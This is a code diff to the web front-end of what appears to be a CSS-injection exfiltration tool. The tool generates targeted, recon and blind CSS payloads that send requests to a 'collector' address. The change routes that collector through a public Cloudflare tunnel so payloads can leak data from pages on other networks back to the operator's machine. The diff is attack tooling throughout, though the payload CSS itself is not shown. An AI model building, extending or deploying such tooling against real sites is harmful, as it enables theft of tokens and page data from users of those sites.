@@ -177,7 +177,8 @@
     <button class="btn btn-outline" id="modeBlind">blind</button>
   </div>
   <div class="note" style="text-align:center;margin:-8px 0 16px">
-    <label><input type="checkbox" id="dropScheme"> drop http(s): from payload URLs &mdash; slightly smaller, but only works on pages using the same scheme as this one</label>
+    <label><input type="checkbox" id="dropScheme"> drop http(s): from payload URLs &mdash; slightly smaller, but only works on pages using the same scheme as the address below</label>
+    <div>payloads send requests to <span id="collector" style="color:#ccc"></span></div>
   </div>
 
   <div class="panel targeted-only">
@@ -442,9 +443,13 @@ function updateWindowOptions() {
   limitWindows(win, hex);
 }
 
-// The collector address to put in payloads.
-function collectorOrigin() {
-  const { origin } = window.location;
+// The collector address to put in payloads: the tunnel's, if the server has one
+// open. Asked for each time, as the tunnel can close.
+async function collectorOrigin() {
+  const { tunnel } = await (await fetch('/api/collector')).json();
+  const origin = tunnel || window.location.origin;
+  document.getElementById('collector').textContent = origin +
+    (tunnel ? ' (public Cloudflare tunnel, forwarded to this machine)' : ' (this server; start it with --tunnel to reach other networks)');
   return document.getElementById('dropScheme').checked ? schemeRelative(origin) : origin;
 }
 
@@ -553,6 +558,7 @@ async function checkToken() {
 }
 
 async function init() {
+  await collectorOrigin();
   const res = await fetch('/config');
   CONFIG = await res.json();
 
@@ -614,7 +620,7 @@ async function init() {
     const mode = document.getElementById('copyMode').value;
     // Wait for any in-flight apply so the payload reflects the latest config.
     await applyPromise;
-    const css = generateCSS(CONFIG, collectorOrigin());
+    const css = generateCSS(CONFIG, await collectorOrigin());
     try {
       if (mode === 'test') {
         await copyAsHtml(css);
@@ -852,7 +858,7 @@ function initBlind() {
       });
       const data = await res.json();
       if (!res.ok) throw new Error(data.error || 'configuration failed');
-      const css = FragBlind.generateOneShotCSS(data.fields, cfg, collectorOrigin());
+      const css = FragBlind.generateOneShotCSS(data.fields, cfg, await collectorOrigin());
       renderResults({ status: 'waiting' });
       await copyPayload(css, document.getElementById('oneShotCopyMode').value, status);
     } catch (error) {
@@ -879,7 +885,7 @@ function initBlind() {
       status.className = 'status';
       return;
     }
-    const css = FragBlind.generateReconCSS({ targets }, collectorOrigin());
+    const css = FragBlind.generateReconCSS({ targets }, await collectorOrigin());
     copyPayload(css, document.getElementById('reconCopyMode').value, status);
   });
 
@@ -908,7 +914,7 @@ function initBlind() {
       return;
     }
     renderResults({ status: 'waiting' });
-    copyPayload(FragBlind.generateBlindCSS(data.fields, collectorOrigin()), document.getElementById('blindCopyMode').value, status);
+    copyPayload(FragBlind.generateBlindCSS(data.fields, await collectorOrigin()), document.getElementById('blindCopyMode').value, status);
   });
 
   document.getElementById('blindRefreshBtn').addEventListener('click', () => { checkRecon(); checkBlindTokens(); });
